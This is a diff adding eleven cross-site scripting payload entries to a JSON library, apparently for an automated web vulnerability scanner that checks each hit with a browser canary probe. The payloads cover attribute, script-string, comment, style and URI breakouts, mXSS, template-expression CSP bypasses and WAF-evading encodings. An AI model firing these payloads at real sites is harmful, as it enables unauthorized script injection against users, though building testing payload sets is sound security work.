@@ -88,5 +88,115 @@
     "encoding": "html_entity",
     "expected_signal": "entity-encoded or raw tag executes after decode",
     "verify": "embed canary nonce, browser xss_probe executed=true (dialog/console/canary_window) + proof screenshot; benign negative control executed=false"
+  },
+  {
+    "bug_class": "xss",
+    "context": "html body reflection",
+    "tech": "html",
+    "waf": "generic",
+    "payload": "<svg><animate onbegin=alert(1) attributeName=x dur=1s>",
+    "encoding": "none",
+    "expected_signal": "animate onbegin executes where the svg tag itself is filtered",
+    "verify": "embed canary nonce, browser xss_probe executed=true (dialog/console/canary_window) + proof screenshot; benign negative control executed=false"
+  },
+  {
+    "bug_class": "xss",
+    "context": "html body reflection (entity differential)",
+    "tech": "html",
+    "waf": "generic",
+    "payload": "&lt;svg onload=alert(1)&gt;",
+    "encoding": "html-entity",
+    "expected_signal": "diagnostic: entities decoded by a downstream parser vs preserved as inert text distinguishes parser/escaper layers",
+    "verify": "embed canary nonce, browser xss_probe executed=true (dialog/console/canary_window) + proof screenshot; benign negative control executed=false"
+  },
+  {
+    "bug_class": "xss",
+    "context": "html body reflection (double encoding differential)",
+    "tech": "html",
+    "waf": "generic",
+    "payload": "%253Csvg%2520onload%253Dalert(1)%253E",
+    "encoding": "double-url",
+    "expected_signal": "diagnostic: single decode stays inert; double decode by backend renders markup",
+    "verify": "embed canary nonce, browser xss_probe executed=true (dialog/console/canary_window) + proof screenshot; benign negative control executed=false"
+  },
+  {
+    "bug_class": "xss",
+    "context": "attribute value unquoted",
+    "tech": "html",
+    "waf": "none",
+    "payload": "x onmouseover=alert(1)",
+    "encoding": "none",
+    "expected_signal": "space breaks out of unquoted attribute; handler fires on hover",
+    "verify": "embed canary nonce, browser xss_probe executed=true (dialog/console/canary_window) + proof screenshot; benign negative control executed=false"
+  },
+  {
+    "bug_class": "xss",
+    "context": "script string double quote",
+    "tech": "javascript",
+    "waf": "none",
+    "payload": "\";alert(1);//",
+    "encoding": "none",
+    "expected_signal": "string breakout executes in double-quoted JS string sink",
+    "verify": "embed canary nonce, browser xss_probe executed=true (dialog/console/canary_window) + proof screenshot; benign negative control executed=false"
+  },
+  {
+    "bug_class": "xss",
+    "context": "script template literal (DOM sink)",
+    "tech": "javascript",
+    "waf": "none",
+    "payload": "${alert(1)}",
+    "encoding": "none",
+    "expected_signal": "template interpolation evaluates when reflected into a JS template literal / innerHTML sink",
+    "verify": "embed canary nonce, browser xss_probe executed=true (dialog/console/canary_window) + proof screenshot; benign negative control executed=false"
+  },
+  {
+    "bug_class": "xss",
+    "context": "html comment",
+    "tech": "html",
+    "waf": "none",
+    "payload": "--><svg onload=alert(1)>",
+    "encoding": "none",
+    "expected_signal": "comment breakout executes",
+    "verify": "embed canary nonce, browser xss_probe executed=true (dialog/console/canary_window) + proof screenshot; benign negative control executed=false"
+  },
+  {
+    "bug_class": "xss",
+    "context": "style element context",
+    "tech": "html",
+    "waf": "none",
+    "payload": "</style><svg onload=alert(1)>",
+    "encoding": "none",
+    "expected_signal": "style breakout executes",
+    "verify": "embed canary nonce, browser xss_probe executed=true (dialog/console/canary_window) + proof screenshot; benign negative control executed=false"
+  },
+  {
+    "bug_class": "xss",
+    "context": "url attribute href",
+    "tech": "html",
+    "waf": "none",
+    "payload": "javascript:alert(1)",
+    "encoding": "none",
+    "expected_signal": "click executes javascript: URI in href sink",
+    "verify": "embed canary nonce, browser xss_probe executed=true (dialog/console/canary_window) + proof screenshot; benign negative control executed=false"
+  },
+  {
+    "bug_class": "xss",
+    "context": "math/svg integration (mXSS)",
+    "tech": "html",
+    "waf": "generic",
+    "payload": "<math><mtext><script>alert(1)</script>",
+    "encoding": "none",
+    "expected_signal": "foreign-content mutation turns inert markup executable in HTML parsers",
+    "verify": "embed canary nonce, browser xss_probe executed=true (dialog/console/canary_window) + proof screenshot; benign negative control executed=false"
+  },
+  {
+    "bug_class": "xss",
+    "context": "client template expression",
+    "tech": "javascript",
+    "waf": "generic",
+    "payload": "{{constructor.constructor('alert(1)')()}}",
+    "encoding": "none",
+    "expected_signal": "framework template expression evaluates despite CSP blocking inline script tags",
+    "verify": "embed canary nonce, browser xss_probe executed=true (dialog/console/canary_window) + proof screenshot; benign negative control executed=false"
   }
 ]
